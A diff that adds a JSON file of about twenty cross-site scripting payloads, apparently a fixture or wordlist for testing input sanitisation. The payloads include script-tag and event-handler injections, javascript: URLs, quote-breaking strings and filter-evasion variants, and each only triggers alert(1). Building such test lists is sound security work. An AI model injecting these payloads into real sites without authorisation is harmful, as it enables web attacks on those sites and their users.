@@ -1,0 +1,24 @@
+{
+  "script-tag": "<script>alert(1)</script>",
+  "script-dquote": "\"><script>alert(1)</script>",
+  "script-squote": "'><script>alert(1)</script>",
+  "img-onerror": "<img src=x onerror=alert(1)>",
+  "img-onerror-dq": "\"><img src=x onerror=alert(1)>",
+  "svg-onload": "<svg/onload=alert(1)>",
+  "svg-onload2": "<svg onload=alert(1)>",
+  "body-onload": "<body onload=alert(1)>",
+  "iframe-js": "<iframe src=javascript:alert(1)>",
+  "details-ontoggle": "<details open ontoggle=alert(1)>",
+  "a-javascript": "<a href=\"javascript:alert(1)\">x</a>",
+  "math-mglyph": "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>",
+  "js-break-sq": "'-alert(1)-'",
+  "js-break-dq": "\\\";alert(1);//",
+  "script-close": "</script><script>alert(1)</script>",
+  "script-nested": "<scr<script>ipt>alert(1)</script>",
+  "img-quoted": "<img src=\"x\" onerror=\"alert(1)\">",
+  "autofocus-input": "\" autofocus onfocus=\"alert(1)",
+  "select-focus": "\"><select onfocus=alert(1) autofocus>",
+  "video-source": "\"><video><source onerror=alert(1)>",
+  "form-action": "\"><form action=javascript:alert(1)><input type=submit>"
+}
+
